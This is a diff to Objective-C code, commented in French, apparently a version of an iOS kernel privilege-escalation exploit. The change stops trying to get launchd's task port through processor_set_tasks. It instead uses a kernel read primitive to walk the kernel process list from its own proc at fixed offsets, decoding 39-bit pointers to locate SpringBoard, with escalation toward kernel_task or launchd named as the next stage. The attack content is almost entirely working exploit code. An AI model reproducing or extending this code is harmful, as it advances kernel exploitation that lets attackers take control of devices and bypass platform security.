@@ -1660,19 +1660,20 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         @"B1 SKIP scratch test (v89: proven 5x, saves ~6 ops) scratch=%#llx",
         scratch]];
 
-    // v131: B1b -- MESURE PURE, zero lecture et zero ecriture noyau.
+    // v132: B1b -- MESURE PURE: marcher la liste des processus depuis NOTRE proc.
     //
-    // v130 a montre que proc_listallpids est refuse (n=0).  Plutot que de
-    // parcourir le hash PID (des centaines de lectures, hors budget ANE), on
-    // teste l'API Mach processor_set_tasks : elle rend les ports de tache de
-    // TOUS les processus.  Si elle est autorisee, on obtient directement le
-    // port de tache de launchd (pid 1), sans aucune ecriture noyau et sans
-    // passer par SpringBoard.
+    // v130 : proc_listallpids refuse (n=0).  v131 : processor_set_tasks refuse
+    // (kr=4).  Reste la liste des processus, mais SANS allproc : notre proc est
+    // deja resolu et proc+0x00 est le maillon suivant (le clone amont lit la
+    // meme chose dans sa sonde).  On marche donc depuis notre proc.
     //
-    // On ne fait que des appels Mach en espace utilisateur : aucun dereferencement
-    // d'adresse noyau, donc aucun risque pour l'appareil.  On verifie ensuite,
-    // en lecture seule, ce que le port permet : task_info et task_threads.
-    // Aucune modification d'etat n'est tentee dans ce run.
+    // Cout : 2 lectures par processus (maillon + pid), plus 1 pour le nom des
+    // seuls pid petits -- c'est la que SpringBoard se trouve.  Le budget est
+    // borne et la progression est journalisee : ce run mesure donc aussi la
+    // limite reelle de l'ANE, ce qui etait inconnu jusqu'ici.
+    //
+    // Aucune ecriture noyau.  Chaque maillon est decode (39 bits) et verifie
+    // canonique AVANT d'etre dereference : c'est la regle qui a sauvé v124.
     BOOL escalated = NO;
     BOOL heapWriteOK = YES;
     uint64_t selfPort = 0, ipcSpace = 0, ipcTable = 0;
@@ -1682,99 +1683,89 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
     uint32_t freeIeBits = 0;
     uint64_t taskAddr = 0;
     int b1bOps = 0;
-    const int B1B_BUDGET = 2;
+    const int B1B_BUDGET = 600;
+    const uint64_t kVA39 = 0x7FFFFFFFFFULL;
+    const uint64_t kSign39 = 0x4000000000ULL;
+
+    uint64_t (^dec39)(uint64_t) = ^uint64_t(uint64_t raw) {
+        uint64_t v = raw & kVA39;
+        if (v & kSign39) v |= ~kVA39;
+        return v;
+    };
 
     if (p && [self chainLooksLikeKernelPointer:myUcred] && krw_is_f2b_available()) {
 
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v131 selfpid=%d", getpid()]];
+            @"B1b_SYNC v132 proc=%#llx selfpid=%d", p, getpid()]];
 
-        // ===== S1: processor_set_default =====
-        host_t host = mach_host_self();
-        processor_set_t pset = PROCESSOR_SET_NULL;
-        kern_return_t kr1 = processor_set_default(host, &pset);
-        [self writeRunLog:[NSString stringWithFormat:
-            @"S1_PSET_DEFAULT host=%#x kr=%d pset=%#x", host, kr1, pset]];
-
-        if (kr1 != KERN_SUCCESS || pset == PROCESSOR_SET_NULL) {
-            [self writeRunLog:@"S1 ABORT processor_set_default refuse"];
-            goto b1b_done;
-        }
-
-        // ===== S2: processor_set_tasks =====
-        task_array_t tasks = NULL;
-        mach_msg_type_number_t taskCount = 0;
-        kern_return_t kr2 = processor_set_tasks(pset, &tasks, &taskCount);
-        [self writeRunLog:[NSString stringWithFormat:
-            @"S2_PSET_TASKS kr=%d count=%u", kr2, taskCount]];
-
-        if (kr2 != KERN_SUCCESS || !tasks || taskCount == 0) {
-            [self writeRunLog:@"S2 ABORT processor_set_tasks refuse ou vide"];
-            goto b1b_done;
-        }
-
-        // ===== S3: le pid de chaque tache, et le port de launchd =====
-        {
-            mach_port_name_t launchdPortName = MACH_PORT_NULL;
-            int logged = 0;
-            for (mach_msg_type_number_t i = 0; i < taskCount && i < 512; i++) {
-                int pid = -1;
-                kern_return_t krp = pid_for_task(tasks[i], &pid);
-                if (krp != KERN_SUCCESS) continue;
-                if (logged < 30) {
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S3_TASK i=%u port=%#x pid=%d", i, tasks[i], pid]];
-                    logged++;
-                }
-                if (pid == 1) {
-                    launchdPortName = tasks[i];
-                    [self writeRunLog:[NSString stringWithFormat:
-                        @"S3_LAUNCHD port=%#x pid=1", launchdPortName]];
-                }
+        uint64_t cur = p;
+        int walked = 0;
+        int springboardPid = -1;
+        for (int step = 0; step < 400 && b1bOps < B1B_BUDGET - 6; step++) {
+            uint64_t rawNext = 0;
+            int sNext = krw_kreadbuf(cur + 0x00, &rawNext, sizeof(rawNext));
+            b1bOps++;
+            uint32_t pid = 0;
+            int sPid = krw_kreadbuf(cur + 0x60, &pid, sizeof(pid));
+            b1bOps++;
+            if (sNext != KRWStatusOK || sPid != KRWStatusOK) {
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S_WALK step=%d cur=%#llx sNext=%d sPid=%d -> arret",
+                    step, cur, sNext, sPid]];
+                break;
             }
-            [self writeRunLog:[NSString stringWithFormat:
-                @"S3_RESULT tasks=%u logged=%d launchdPort=%#x",
-                taskCount, logged, launchdPortName]];
-
-            // ===== S4: ce que le port de launchd permet, en lecture seule =====
-            if (launchdPortName != MACH_PORT_NULL) {
-                struct task_basic_info tbi;
-                mach_msg_type_number_t cnt = TASK_BASIC_INFO_COUNT;
-                kern_return_t kri = task_info(launchdPortName, TASK_BASIC_INFO,
-                    (task_info_t)&tbi, &cnt);
+            if (walked < 40 || (walked % 50) == 0) {
                 [self writeRunLog:[NSString stringWithFormat:
-                    @"S4_TASKINFO kr=%d suspend=%d vsize=%#llx rss=%#llx",
-                    kri, tbi.suspend_count, tbi.virtual_size, tbi.resident_size]];
+                    @"S_WALK step=%d proc=%#llx pid=%u next=%#llx ops=%d",
+                    step, cur, pid, rawNext, b1bOps]];
+            }
+            walked++;
 
-                thread_act_array_t threads = NULL;
-                mach_msg_type_number_t threadCount = 0;
-                kern_return_t krt = task_threads(launchdPortName, &threads,
-                    &threadCount);
-                [self writeRunLog:[NSString stringWithFormat:
-                    @"S4_THREADS kr=%d count=%u", krt, threadCount]];
-                if (krt == KERN_SUCCESS && threads && threadCount > 0) {
+            // le nom n'est lu que pour les pid petits : c'est la que se trouve
+            // SpringBoard (l'amont utilise 37 dans sa demo)
+            if (pid >= 2 && pid <= 64) {
+                char nm[24];
+                memset(nm, 0, sizeof(nm));
+                int sName = krw_kreadbuf(cur + 0x56d, nm, sizeof(nm) - 1);
+                b1bOps++;
+                if (sName == KRWStatusOK) {
                     [self writeRunLog:[NSString stringWithFormat:
-                        @"S4_FIRST_THREAD port=%#x", threads[0]]];
-                    vm_deallocate(mach_task_self(), (vm_address_t)threads,
-                        threadCount * sizeof(thread_act_t));
-                }
-                if (kri == KERN_SUCCESS && krt == KERN_SUCCESS) {
-                    escalated = YES;
-                    [self writeRunLog:@"S4 port de launchd UTILISABLE en lecture"];
+                        @"S_NAME pid=%u name=\"%s\" proc=%#llx", pid, nm, cur]];
+                    if (strstr(nm, "SpringBoard") != NULL) {
+                        springboardPid = (int)pid;
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S_SPRINGBOARD pid=%d proc=%#llx ops=%d",
+                            springboardPid, cur, b1bOps]];
+                        break;
+                    }
                 }
             }
 
-            vm_deallocate(mach_task_self(), (vm_address_t)tasks,
-                taskCount * sizeof(task_t));
+            uint64_t nxt = dec39(rawNext);
+            if (![self chainLooksLikeKernelPointer:nxt]) {
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S_WALK step=%d maillon non canonique raw=%#llx dec=%#llx -> arret",
+                    step, rawNext, nxt]];
+                break;
+            }
+            if (nxt == cur || nxt == p) {
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S_WALK step=%d boucle sur %#llx -> arret", step, nxt]];
+                break;
+            }
+            cur = nxt;
         }
+        [self writeRunLog:[NSString stringWithFormat:
+            @"S_RESULT walked=%d springboard=%d ops=%d budget=%d",
+            walked, springboardPid, b1bOps, B1B_BUDGET]];
 
     b1b_done:;
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v131: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d escalated=%d",
-        ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps, escalated ? 1 : 0]];
+        @"B1b v132: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
     uint64_t targetProcRo = 0;
